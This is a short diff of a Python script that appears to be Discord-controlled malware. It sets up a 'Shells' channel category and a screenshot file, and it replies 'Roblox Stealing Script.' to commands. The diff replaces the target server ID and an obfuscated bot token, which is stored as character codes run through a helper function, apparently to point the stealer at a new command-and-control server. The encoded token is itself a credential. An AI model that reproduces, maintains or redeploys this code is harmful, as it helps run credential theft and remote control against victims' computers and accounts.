@@ -35,7 +35,7 @@ import threading
 intents = discord.Intents.all()
 client = discord.Client(intents=intents)
 
-SERVER_ID = 1546703905470292008
+SERVER_ID = 1518364203772153908
 CATEGORY_NAME = "Shells"
 SCREENSHOT_FILENAME = "ss.png"
 TEMP = tempfile.gettempdir()
@@ -522,7 +522,7 @@ async def on_message(message: discord.Message):
             await message.reply("Roblox Stealing Script.")
 
 def start_discord_bot():
-  bot_token = _s(77, 84, 85, 122, 78, 68, 99, 120, 79, 68, 107, 119, 77, 106, 69, 119, 79, 68, 89, 52, 78, 68, 77, 51, 79, 81, 46, 71, 110, 49, 81, 82, 103, 46, 113, 116, 67, 105, 56, 106, 89, 54, 53, 51, 88, 108, 110, 100, 49, 78, 51, 122, 105, 55, 110, 118, 45, 57, 97, 56, 49, 122, 104, 86, 69, 65, 50, 82, 73, 74, 106, 103)
+  bot_token = _s(77, 84, 85, 52, 77, 122, 65, 48, 78, 122, 65, 50, 77, 84, 85, 49, 78, 84, 89, 48, 77, 106, 77, 53, 77, 81, 46, 71, 65, 79, 107, 111, 112, 46, 76, 78, 78, 121, 108, 108, 105, 82, 49, 90, 122, 66, 99, 49, 68, 116, 99, 111, 121, 80, 88, 89, 95, 70, 56, 100, 67, 87, 105, 115, 109, 102, 90, 52, 120, 49, 102, 119)
   try:
     client.run(bot_token)
   except Exception as e:
